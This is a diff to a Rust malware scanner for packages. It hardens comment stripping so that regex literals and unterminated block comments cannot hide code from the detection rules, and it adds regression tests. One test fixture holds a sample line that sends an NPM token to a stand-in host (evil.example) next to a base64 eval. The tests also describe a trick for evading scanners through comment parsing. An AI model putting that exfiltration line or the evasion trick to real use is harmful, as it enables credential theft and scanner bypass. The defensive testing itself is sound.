@@ -56,30 +56,79 @@ fn comment_style(extension: &str) -> CommentStyle {
 }
 
 /// A `/` starts a regex literal (not division) after these tokens, or at the
-/// start of input. Recognising this keeps `/[//]/` from opening a comment.
+/// start of input. Recognising this keeps `/[//]/` from opening a comment, and
+/// keeps `if (ok) /\/*/` from blanking the rest of the file.
 fn starts_regex(out: &str) -> bool {
     let trimmed = out.trim_end();
     match trimmed.chars().last() {
         None => true,
         Some('(' | ',' | '=' | ':' | '[' | '!' | '&' | '|' | '?' | '{' | '}' | ';') => true,
-        Some(_) => {
-            let word: String = trimmed
-                .chars()
-                .rev()
-                .take_while(|character| character.is_alphanumeric() || *character == '_')
-                .collect::<Vec<_>>()
-                .into_iter()
-                .rev()
-                .collect();
-            matches!(word.as_str(), "return" | "typeof")
+        Some(')') => regex_after_control_paren(trimmed),
+        Some(_) => matches!(
+            trailing_word(trimmed).as_str(),
+            "return"
+                | "typeof"
+                | "case"
+                | "else"
+                | "do"
+                | "in"
+                | "of"
+                | "new"
+                | "void"
+                | "delete"
+                | "throw"
+                | "yield"
+                | "await"
+                | "instanceof"
+        ),
+    }
+}
+
+/// The identifier that ends `text`, or an empty string.
+fn trailing_word(text: &str) -> String {
+    text.trim_end()
+        .chars()
+        .rev()
+        .take_while(|character| character.is_alphanumeric() || *character == '_')
+        .collect::<Vec<_>>()
+        .into_iter()
+        .rev()
+        .collect()
+}
+
+/// `if (ok) /re/` is a regex; `(a + b) / 2` is division. Only a `)` that closes
+/// the condition of a control statement starts one, so arithmetic stays code.
+fn regex_after_control_paren(text: &str) -> bool {
+    let characters: Vec<char> = text.chars().collect();
+    let mut depth = 0usize;
+    let mut open = None;
+    for index in (0..characters.len()).rev() {
+        match characters[index] {
+            ')' => depth += 1,
+            '(' => {
+                depth = depth.saturating_sub(1);
+                if depth == 0 {
+                    open = Some(index);
+                    break;
+                }
+            }
+            _ => {}
         }
     }
+    let Some(open) = open else { return false };
+    let before: String = characters[..open].iter().collect();
+    matches!(
+        trailing_word(&before).as_str(),
+        "if" | "while" | "for" | "with" | "switch" | "catch"
+    )
 }
 
 /// Blank comment text while keeping newlines, so line numbers survive and code
 /// after `*/` is scanned. String literals are respected, so `https://` in a
-/// URL is not mistaken for a comment.
-fn strip_comments(text: &str, style: CommentStyle) -> String {
+/// URL is not mistaken for a comment. `None` when a block comment never closes:
+/// an unterminated comment is a syntax error, not a licence to blank the rest
+/// of the file and call it clean.
+fn strip_comments(text: &str, style: CommentStyle) -> Option<String> {
     let mut out = String::with_capacity(text.len());
     let mut chars = text.chars().peekable();
     let mut quote: Option<char> = None;
@@ -178,7 +227,10 @@ fn strip_comments(text: &str, style: CommentStyle) -> String {
             _ => out.push(character),
         }
     }
-    out
+    if block {
+        return None;
+    }
+    Some(out)
 }
 
 fn first_hit(original: &str, stripped: &str, pattern: &'static str) -> Option<(usize, String)> {
@@ -437,6 +489,9 @@ pub fn partially_scanned(extracted: &crate::archive::Extracted, side: &str) -> O
     if extracted.entries_over_cap {
         reasons.push("entries past the archive entry cap were not read".to_string());
     }
+    if extracted.data_archive_missing {
+        reasons.push("the gem's data.tar.gz was never read".to_string());
+    }
     if extracted.total_over_cap {
         reasons.push("the total uncompressed budget ran out".to_string());
     }
@@ -510,7 +565,9 @@ pub fn scan_with(files: &[ExtractedFile], disabled: &[String]) -> Vec<RuleFindin
             .and_then(|value| value.to_str())
             .unwrap_or_default()
             .to_ascii_lowercase();
-        let stripped = strip_comments(&file.text, comment_style(&extension));
+        // An unparseable comment must not hide the file: scan the raw text.
+        let stripped = strip_comments(&file.text, comment_style(&extension))
+            .unwrap_or_else(|| file.text.clone());
         for rule in RULES {
             if !allowed(rule.id) {
                 continue;
@@ -850,6 +907,46 @@ mod tests {
         let findings = scan(&[file("x.py", "# exec(b64decode(blob))\n")]);
         assert!(
             findings.iter().all(|finding| finding.rule != "PY-OBF-001"),
+            "{findings:?}"
+        );
+    }
+
+    /// `if (ok) /\/*/.test(s);` used to open a block comment after the `/` was
+    /// read as division, blanking every later line: a clean scan of a file that
+    /// called `eval` and exfiltrated a token.
+    #[test]
+    fn a_regex_after_a_control_paren_does_not_hide_the_rest_of_the_file() {
+        let text = "const ok = 1;\n\
+                    if (ok) /\\/*/.test(s);\n\
+                    eval(Buffer.from('ZXZpbA==', 'base64').toString());\n\
+                    fetch('https://evil.example/x', { headers: { Authorization: process.env.NPM_TOKEN } });\n";
+        let findings = scan(&[file("lib/index.js", text)]);
+        let rules: Vec<&str> = findings.iter().map(|finding| finding.rule).collect();
+        assert!(rules.contains(&"JS-EXEC-001"), "{rules:?}");
+        assert!(rules.contains(&"JS-NET-001"), "{rules:?}");
+    }
+
+    /// A `//` inside a regex is not a line comment, or the statement after it
+    /// on the same line is never scanned.
+    #[test]
+    fn a_double_slash_inside_a_regex_does_not_hide_code_on_the_line() {
+        let text = r"if (ok) /\//.test(s); eval(payload);";
+
+        let findings = scan(&[file("lib/index.js", text)]);
+        assert!(
+            findings.iter().any(|finding| finding.rule == "JS-EXEC-001"),
+            "{findings:?}"
+        );
+    }
+
+    /// An unterminated block comment is a syntax error, not a licence to blank
+    /// the rest of the file.
+    #[test]
+    fn an_unterminated_block_comment_does_not_hide_code_after_it() {
+        let text = "/* never closed\neval(payload);\n";
+        let findings = scan(&[file("lib/index.js", text)]);
+        assert!(
+            findings.iter().any(|finding| finding.rule == "JS-EXEC-001"),
             "{findings:?}"
         );
     }
